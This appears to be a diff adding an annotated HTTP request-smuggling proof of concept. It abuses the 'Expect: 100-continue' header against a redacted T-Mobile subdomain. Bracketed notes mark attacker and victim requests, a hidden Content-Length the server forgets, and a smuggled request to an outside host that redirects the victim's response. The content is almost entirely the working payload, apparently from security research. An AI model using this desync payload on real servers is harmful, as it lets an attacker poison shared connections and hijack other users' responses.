@@ -1,0 +1,18 @@
+{[!!!attacker!!!]GET /logout HTTP/1.1
+Host: <redacted>.t-mobile.com
+Expect: 100-continue[!!!visible - but bad implementation!!!]
+Content-Length: 89[!!!hidden - forgets after 100 continue resp!!!]
+
+}[!!!recv 100 continue response!!!][!!!forget next data is body!!!]{[!!!attacker!!!]GET /logout HTTP/1.1
+Host: <redacted>.t-mobile.com
+Content-Length: 91
+????: ??????
+
+Get / HTTP/1.1
+Host: <redacted>.t-mobile.com
+
+GET http://psres.net/assets HTTP/1.1
+X: y}[!!!recv response 1 & 2 here!!!]{[!!!victim!!!]GET / HTTP/1.1
+Host: <redacted>.t-mobile.com
+
+}[!!!recv redirect response 3 here!!!]{
